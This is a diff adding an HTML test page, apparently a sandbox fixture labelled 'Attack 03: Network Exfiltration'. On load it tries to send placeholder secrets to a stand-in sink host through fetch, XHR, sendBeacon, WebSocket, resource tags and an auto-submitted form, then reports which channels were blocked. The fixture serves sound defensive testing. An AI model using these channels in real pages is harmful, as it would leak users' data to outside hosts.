@@ -1,0 +1,96 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <title>pending</title>
+  <link rel="stylesheet" href="__SINK_HTTP__/exfil-link.css">
+</head>
+<body>
+  <h1>Attack 03: Network Exfiltration</h1>
+  <img src="__SINK_HTTP__/exfil-img.png" alt="probe">
+  <script src="__SINK_HTTP__/exfil-script.js"></script>
+  <form id="f" method="POST" action="__SINK_HTTP__/exfil-form">
+    <input type="hidden" name="secret" value="exfil-form-payload">
+  </form>
+  <pre id="result">running</pre>
+  <script>
+    (function () {
+      var outcomes = {};
+      var pending = 0;
+      function finish() {
+        if (pending > 0) return;
+        var report = JSON.stringify({ done: true, outcomes: outcomes });
+        document.getElementById("result").textContent = report;
+        document.title = report;
+      }
+
+      // 1. fetch
+      pending++;
+      try {
+        fetch("__SINK_HTTP__/exfil-fetch?d=1")
+          .then(function (r) { outcomes.fetch = "ok:" + r.status; })
+          .catch(function (e) { outcomes.fetch = "blocked:" + (e && e.name); })
+          .finally(function () { pending--; finish(); });
+      } catch (e) {
+        outcomes.fetch = "threw:" + e.name;
+        pending--;
+      }
+
+      // 2. XHR
+      pending++;
+      try {
+        var xhr = new XMLHttpRequest();
+        xhr.open("GET", "__SINK_HTTP__/exfil-xhr?d=2", true);
+        xhr.onload = function () { outcomes.xhr = "ok:" + xhr.status; pending--; finish(); };
+        xhr.onerror = function () { outcomes.xhr = "blocked"; pending--; finish(); };
+        xhr.send();
+      } catch (e) {
+        outcomes.xhr = "threw:" + e.name;
+        pending--;
+      }
+
+      // 3. sendBeacon
+      try {
+        var sent = navigator.sendBeacon ? navigator.sendBeacon("__SINK_HTTP__/exfil-beacon", "secret") : false;
+        outcomes.beacon = sent ? "sent" : "blocked";
+      } catch (e) {
+        outcomes.beacon = "threw:" + e.name;
+      }
+
+      // 4. WebSocket
+      pending++;
+      try {
+        var ws = new WebSocket("__SINK_WS__/exfil-ws");
+        var wsSettled = false;
+        function settleWs(state) {
+          if (wsSettled) return;
+          wsSettled = true;
+          outcomes.ws = state;
+          pending--;
+          finish();
+        }
+        ws.onopen = function () {
+          try { ws.send("exfil-ws-payload"); } catch (_) {}
+          settleWs("open");
+        };
+        ws.onerror = function () { settleWs("blocked"); };
+        ws.onclose = function () { settleWs("closed"); };
+        setTimeout(function () { settleWs("timeout"); }, 1200);
+      } catch (e) {
+        outcomes.ws = "threw:" + e.name;
+        pending--;
+      }
+
+      // 5. form submit
+      try {
+        document.getElementById("f").submit();
+        outcomes.form = "submitted";
+      } catch (e) {
+        outcomes.form = "threw:" + e.name;
+      }
+
+      finish();
+    })();
+  </script>
+</body>
+</html>
